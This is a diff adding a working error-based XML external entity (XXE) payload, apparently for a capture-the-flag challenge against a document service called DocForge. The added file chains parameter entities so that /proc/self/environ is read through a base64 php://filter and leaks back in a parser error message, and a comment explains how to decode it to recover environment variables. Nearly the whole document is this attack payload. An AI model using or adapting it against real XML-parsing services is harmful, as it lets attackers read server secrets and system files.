@@ -1,0 +1,9 @@
+<!-- Error-based read of /proc/self/environ. environ is NUL-separated, so it is
+     base64-encoded first (php://filter) to survive the URI. The content comes
+     back inside the parser error that DocForge returns in its "warnings" field.
+     base64-decode the string after "nonexistent/" to recover the environment
+     (including FLAG_PATH). -->
+<!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/proc/self/environ">
+<!ENTITY % eval "<!ENTITY &#x25; err SYSTEM 'file:///nonexistent/%file;'>">
+%eval;
+%err;
